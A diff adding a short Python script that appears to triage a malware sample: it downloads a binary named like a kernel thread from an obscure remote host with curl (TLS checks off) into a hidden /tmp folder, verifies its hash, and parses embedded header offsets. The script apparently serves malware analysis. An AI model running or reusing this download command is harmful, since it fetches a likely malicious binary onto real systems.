@@ -1,0 +1,17 @@
+L('TAG','1088963');L('TS',time.strftime('%Y-%m-%dT%H:%M:%SZ',time.gmtime()))
+D='/tmp/.w96old2-1088963'
+sh('mkdir -p '+D)
+U='https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e'
+P=D+'/kworker-u8-ac0e'
+if not os.path.exists(P):sh('curl -sk -m 120 -o '+P+' "'+U+'"')
+try:b0=open(P,'rb').read()
+except Exception as e:L('DLERR',repr(e));b0=''
+n=len(b0);sha=hashlib.sha256(b0).hexdigest() if n else ''
+L('SZ',n,'SHA',sha)
+if n!=7804892 or sha!='3f1819476d0bd64c64ec7c5fc13efafdaeaf3952d385b064d0d757e1e0079eb5':
+ L('OLD_SAMPLE_GONE');print('===END===');sys.stdout.flush();sys.exit(0)
+ho=u32(b0,n-8);mg=u32(b0,n-4);h=b0[ho:ho+0x5c]
+m4=ord(h[4]);m5=ord(h[5]);f8=u32(h,8);fc=u32(h,12);f4c=u32(h,0x4c)
+off=ho-fc-f4c
+L('HDR',hx(h));L('HO',hex(ho),'MG',hex(mg),'OFF',hex(off),'FC',fc,'F4C',f4c)
+L('ISELF',b0[:4]==chr(127)+'ELF',hx(b0[:16]))
